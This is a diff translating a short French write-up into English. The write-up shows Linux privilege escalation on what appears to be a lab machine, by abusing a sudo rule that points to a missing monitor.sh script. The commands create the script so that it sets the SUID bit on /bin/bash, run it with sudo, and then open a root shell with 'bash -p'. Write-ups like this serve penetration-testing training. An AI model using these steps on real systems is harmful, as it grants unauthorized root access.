@@ -2,13 +2,13 @@
 icon: terminal
 ---
 
-# Sudo (fichier introuvable) - Élévation de privilèges Linux
+# Sudo (file not found) - Linux Privilege Escalation
 
-Nous découvrons une vulnérabilité liée à l'exécution de scripts avec des privilèges sudo.
+We discover a vulnerability related to script execution with sudo privileges.
 
 <figure><img src="../../.gitbook/assets/image (2575).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier `monitor.sh` semble être introuvable, mais nous pouvons créer un script qui sera exécuté en tant que root. Nous commençons par créer les répertoires nécessaires :
+The `monitor.sh` file seems to be impossible, but we can create a script that will be run as root. We start by creating the necessary directories:
 
 ```bash
 cd /home/nibbler
@@ -18,19 +18,19 @@ mkdir stuff
 cd !$
 ```
 
-Nous y plaçons le fichier `monitor.sh` avec le contenu suivant :
+We place the `monitor.sh` file with the following content:
 
 ```bash
 chmod u+s /bin/bash
 ```
 
-Nous exécutons ensuite le script avec les privilèges sudo :
+We then run the script with sudo privileges:
 
 ```bash
 sudo /home/nibbler/personal/stuff/monitor.sh
 ```
 
-Cela permet de modifier les permissions de `/bin/bash` en lui ajoutant le bit SUID. Nous exécutons alors la commande suivante pour obtenir un shell avec des privilèges root :
+This allows you to change the permissions of `/bin/bash` by adding the SUID bit. We then execute the following command to get a shell with root privileges:
 
 ```bash
 bash -p
